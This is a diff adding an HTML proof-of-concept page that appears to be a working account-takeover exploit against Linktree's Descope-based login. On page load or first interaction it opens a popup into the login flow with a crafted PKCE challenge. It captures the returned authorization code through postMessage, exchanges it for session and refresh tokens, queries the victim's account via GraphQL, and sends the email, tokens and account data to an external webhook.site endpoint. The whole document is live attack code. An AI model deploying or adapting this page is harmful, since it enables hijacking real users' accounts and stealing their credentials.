@@ -1,0 +1,121 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC</title>
+<style>body{font-family:system-ui;margin:40px;max-width:900px}pre{background:#111;color:#0f0;padding:14px;border-radius:8px;white-space:pre-wrap;word-break:break-all}</style></head>
+<body>
+<h2>PoC page</h2>
+<p id="st">starting...</p>
+<pre id="out">waiting...</pre>
+<script>
+const PROJECT = 'P32ACVpudk8MNftmpf1LR1pW5k8s';
+const CIAM = 'https://ciam.linktr.ee/login/' + PROJECT;
+const HOOK = 'https://webhook.site/a7d3e639-bca7-4e7f-8141-c8f0b38e5b87';
+const out = document.getElementById('out');
+const st = document.getElementById('st');
+const b64url = (buf) => btoa(String.fromCharCode(...new Uint8Array(buf))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+let started = false;
+
+// Named fields, kept in readable order for the webhook view.
+const F = {
+  event: 'linktree-ato-poc',
+  stage: '',
+  ts: '',
+  email: '',
+  sub: '',
+  code: '',
+  exchange_status: '',
+  graphql_status: '',
+  currentUser: '',
+  session_exp: '',
+  refresh_exp: '',
+  page_origin: location.origin,
+  sessionJwt: '',
+  refreshJwt: '',
+  error: ''
+};
+
+function render() {
+  out.textContent = Object.keys(F).filter(k => F[k] !== '').map(k => k + ': ' + F[k]).join('\n');
+}
+
+function report(stage, extra) {
+  Object.assign(F, extra || {});
+  F.stage = stage;
+  F.ts = new Date().toISOString();
+  render();
+  const body = new URLSearchParams(F).toString();
+  // no-cors + urlencoded = simple request, no preflight needed (webhook token has cors:false).
+  fetch(HOOK, {
+    method: 'POST', mode: 'no-cors',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body
+  }).catch(() => {
+    // fallback: GET beacon (fields appear as query params)
+    const img = new Image();
+    img.src = HOOK + '?' + body;
+  });
+}
+
+async function makePkce() {
+  const raw = crypto.getRandomValues(new Uint8Array(32));
+  const verifier = b64url(raw);
+  const digest = await crypto.subtle.digest('SHA-256', raw);
+  const challenge = b64url(digest);
+  return { verifier, challenge };
+}
+
+async function start() {
+  if (started) return;
+  const w = window.open('about:blank', '_blank');
+  if (!w) { st.textContent = 'popup blocked - click/tap anywhere'; return; }
+  started = true;
+  st.textContent = 'popup opened...';
+  report('started');
+  const { verifier, challenge } = await makePkce();
+  window.__verifier = verifier;
+  const origin = location.origin;
+  const cb = CIAM + '?flow=universal-login&redirect_mode=popup&descope-login-flow=universal-login%7C%23%7C1&popup_opener_origin=' + encodeURIComponent(origin);
+  const flowUrl = CIAM + '?flow=mobile-consumer-promotion-set-email&ra-callback=' + encodeURIComponent(cb) + '&ra-challenge=' + challenge + '&ra-initiator=web';
+  w.name = 'descope-wc|' + origin;
+  setTimeout(() => { try { w.location = flowUrl; } catch (e) { report('error', { error: 'nav: ' + e }); } }, 300);
+}
+
+window.addEventListener('message', async (e) => {
+  console.log('MSG', e.origin, JSON.stringify(e.data));
+  if (e.origin !== 'https://ciam.linktr.ee') return;
+  const data = e.data;
+  if (!data || data.action !== 'code' || !data.data || !data.data.code) return;
+  const code = data.data.code;
+  console.log('GOTCODE', code);
+  st.textContent = 'code received, exchanging...';
+  report('code_received', { code });
+  try {
+    const r = await fetch('https://ciam.linktr.ee/v1/flow/exchange', {
+      method: 'POST', headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + PROJECT },
+      body: JSON.stringify({ authorizationCode: code, codeVerifier: window.__verifier })
+    });
+    const j = await r.json();
+    F.exchange_status = String(r.status);
+    if (!j.sessionJwt) { report('error', { exchange_status: String(r.status), error: JSON.stringify(j) }); return; }
+    const p = JSON.parse(atob(j.sessionJwt.split('.')[1].replace(/-/g,'+').replace(/_/g,'/') + '==='));
+    const rp = j.refreshJwt ? JSON.parse(atob(j.refreshJwt.split('.')[1].replace(/-/g,'+').replace(/_/g,'/') + '===')) : {};
+    F.email = p.email || '';
+    F.sub = p.sub || '';
+    F.session_exp = p.exp ? new Date(p.exp * 1000).toISOString() : '';
+    F.refresh_exp = rp.exp ? new Date(rp.exp * 1000).toISOString() : '';
+    F.sessionJwt = j.sessionJwt;
+    F.refreshJwt = j.refreshJwt || '';
+    st.textContent = 'exchanging done, querying GraphQL...';
+    report('exchanged', {});
+    const g = await fetch('https://graph.linktr.ee/graphql', {
+      method: 'POST', headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + j.sessionJwt, 'x-graphql-client-name': 'mobile' },
+      body: JSON.stringify({ query: '{currentUser{id selectedAccount{id uuid tier}}}' })
+    });
+    const gt = await g.text();
+    report('done', { graphql_status: String(g.status), currentUser: gt });
+    st.textContent = 'done';
+  } catch (err) { console.log('ERR', String(err)); report('error', { error: String(err) }); }
+});
+
+if (document.readyState === 'complete') setTimeout(start, 0); else window.addEventListener('load', () => setTimeout(start, 0));
+['pointerdown','mousedown','touchstart','keydown'].forEach(ev => window.addEventListener(ev, () => { if (!started) start(); }, {capture:true, passive:true}));
+</script></body></html>
